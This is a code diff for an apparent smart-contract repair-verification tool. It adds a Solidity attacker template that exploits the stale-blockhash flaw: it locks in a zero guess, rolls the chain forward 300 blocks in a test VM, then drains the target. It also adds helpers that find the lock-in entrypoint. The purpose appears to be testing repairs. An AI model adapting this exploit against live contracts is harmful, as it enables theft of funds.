@@ -1895,6 +1895,41 @@ contract Attacker {
 }
 """
 
+STALE_BLOCKHASH_ATTACKER = _ATTACKER_HEADER + """
+contract Attacker {
+    /// `blockhash(n)` is zero once `n` is more than 256 blocks back. A contract that
+    /// stores a block number with a guess and reads its hash later pays anyone who
+    /// guessed zero and waited: lock in a guess of zero, let 300 blocks pass, settle.
+    ///
+    /// The lock-in is any payable entrypoint taking one 32-byte argument --
+    /// `lockInGuess(bytes32)`, and a `uint` encodes the same zero. Stakes are tried in turn
+    /// because these contracts demand an exact amount. Profit is the test: the attacker
+    /// ends with more than it started, which a guess of zero earns only through a stale
+    /// hash.
+    function attack(address t, uint256[] memory) external payable returns (bool) {
+        uint256 before = address(this).balance;
+        uint256[3] memory stakes = [uint256(1 ether), 0.1 ether, 0];
+        bool placed = false;
+        for (uint256 i = 0; i < stakes.length && !placed; ++i) {
+            (placed, ) = t.call{value: stakes[i]}(
+                abi.encodeWithSignature(__LOCK_SIG__, bytes32(0)));
+        }
+        if (!placed) return false;
+        _roll(block.number + 300);
+        (bool ok, ) = t.call(__DRAIN_CALL__);
+        ok;
+        return address(this).balance > before;
+    }
+
+    function _roll(uint256 n) internal {
+        address(uint160(uint256(keccak256("hevm cheat code"))))
+            .call(abi.encodeWithSignature("roll(uint256)", n));
+    }
+
+    receive() external payable {}
+}
+"""
+
 TIMESTAMP_ATTACKER = _ATTACKER_HEADER + """
 contract Attacker {
     /// Timestamp dependence pays out when a block-time condition happens to hold, so
@@ -2079,6 +2114,7 @@ ATTACKER_BY_PATTERN: dict[str, tuple[str, ...]] = {
     "vuln.access_control_modifier": (ACCESS_CONTROL_ATTACKER,),
     "vuln.unguarded_initializer":   (ACCESS_CONTROL_ATTACKER,),
     "vuln.replace_weak_randomness": (WEAK_RANDOMNESS_ATTACKER, TIMESTAMP_ATTACKER),
+    "vuln.blockhash_window":        (STALE_BLOCKHASH_ATTACKER,),
 }
 
 # Which repair decides the actor when a round plans several.
@@ -2097,6 +2133,7 @@ ACTOR_PRIORITY: tuple[str, ...] = (
     "vuln.access_control_modifier",
     "vuln.unguarded_initializer",
     "vuln.replace_weak_randomness",
+    "vuln.blockhash_window",
     "vuln.check_return_value",
     "vuln.explicit_overflow_check",
 )
@@ -2126,6 +2163,7 @@ def select_attacker(findings: list[dict] | None,
                     fund_sig: str = "deposit()", drain_sig: str = "withdraw()",
                     fund_call: str = "", drain_call: str = "",
                     guess_sig: str = "guess(uint256)", stake: str = "1 ether",
+                    lock_sig: str = "lockInGuess(bytes32)",
                     probe_payloads: str = "        payloads = new bytes[](0);\n",
                     pattern_ids: list[str] | None = None,
                     acc_sig: str = "", _preselected: str = "") -> str:
@@ -2173,6 +2211,7 @@ def select_attacker(findings: list[dict] | None,
                .replace("__DRAIN_SIG__", drain_sig)
                .replace("__PROBE_PAYLOADS__", probe_payloads)
                .replace("__GUESS_SIG__", f'"{guess_sig}"')
+               .replace("__LOCK_SIG__", f'"{lock_sig}"')
                .replace("__ACC_SIG__", f'"{acc_sig or "add(uint256)"}"')
                .replace("__STAKE__", stake))
 
@@ -2404,6 +2443,19 @@ def discover_guess(eps: list[Entrypoint]) -> Entrypoint | None:
     return None
 
 
+def discover_lock(eps: list[Entrypoint]) -> Entrypoint | None:
+    """A payable entrypoint taking one 32-byte argument -- where a guess is locked in.
+
+    `lockInGuess(bytes32)` is the shape; a single `uint` argument is accepted too, since
+    the stale-blockhash actor only ever passes zero and the two encode identically.
+    """
+    for e in eps:
+        if (e.is_payable and len(e.params) == 1
+                and e.params[0][0] in ("bytes32", "uint256", "uint")):
+            return e
+    return None
+
+
 def discover_actors(eps: list[Entrypoint],
                     drain_hint: str = "") -> tuple[Entrypoint | None, Entrypoint | None]:
     """Pick the (fund, drain) entrypoints the adversarial actor should drive.
@@ -2503,6 +2555,7 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
         fund_call=attacker_payload(fund_ep, "deposit()"),
         drain_call=attacker_payload(drain_ep, "withdraw()"),
         guess_sig=(g.sig if (g := discover_guess(eps)) else "guess(uint256)"),
+        lock_sig=(k.sig if (k := discover_lock(eps)) else "lockInGuess(bytes32)"),
         acc_sig=(a.sig if (a := discover_accumulator(eps)) else ""),
         probe_payloads=render_probe_payloads(eps),
     )
